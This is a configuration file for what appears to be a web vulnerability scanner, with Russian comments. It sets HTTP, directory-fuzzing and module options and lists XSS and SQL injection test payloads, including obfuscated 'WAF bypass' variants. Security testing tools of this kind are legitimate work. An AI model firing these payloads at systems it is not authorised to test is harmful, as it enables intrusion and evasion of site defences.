@@ -1,0 +1,70 @@
+# config.yaml
+
+# Основные HTTP настройки
+http:
+  timeout: 15
+  retries: 2
+  retry_wait: 500
+  insecure: true
+  user_agent: "gowebscan-plus/1.0"
+
+# Настройки фильтрации результатов
+filter:
+  ignore_codes: [404, 400]
+  min_body_length: 50
+
+# Настройки аутентификации
+auth:
+  cookie: "sessionid=abc123;" # Пример сессионной куки
+
+# Настройки уведомлений
+notifications:
+  telegram:
+    enabled: false
+    bot_token: "YOUR_BOT_TOKEN"
+    chat_id: "YOUR_CHAT_ID"
+
+# Пути к файлам
+files:
+  common_wordlist: "dir.txt" # встроенный список будет сохранён в файл
+  custom_payloads_file: "custom_payloads.txt" # файл с пользовательскими полезными нагрузками
+  custom_params_file: "params.txt" # файл с пользовательскими параметрами
+
+# Пользовательские полезные нагрузки (дополняют/заменяют встроенные)
+custom_payloads:
+  xss:
+    - "<svg/onload=alert(1337)>"
+    - "`\"><img src=x onerror=confirm(1337)>"
+  sqli:
+    - "1' OR 1=1--"
+    - "1' AND (SELECT 1 FROM dual) --" # Пример для MySQL
+  # ... другие типы ...
+
+# Улучшенные полезные нагрузки с WAF bypass
+waf_bypass:
+  xss:
+    - "<svg/onload=alert(1337)>"
+    - "%3Csvg%2Fonload%3Dalert(1337)%3E" # URL-энкодированный
+    - "<sCrIpT>alert(1337)</ScRiPt>" # case-insensitive
+  sqli:
+    - "1'/**/OR/**/1=1--"
+    - "1%27%20OR%201=1--" # URL-энкодированный
+
+# Настройки модулей
+modules:
+  auto:
+    steps: ["dir", "param", "xss", "sqli", "nosqli", "ssrf", "domxss", "wp"] # Настраиваемый auto
+  dir:
+    threads: 20
+    extensions: ["php", "html", "txt", "js", "json"]
+    codes: [200, 204, 301, 302, 307, 308, 401, 403]
+  fuzz:
+    threads: 10
+  crawl:
+    max_depth: 2
+    max_pages: 50
+  xss:
+    threads: 10
+  sqli:
+    threads: 10
+  # ... другие модули ...
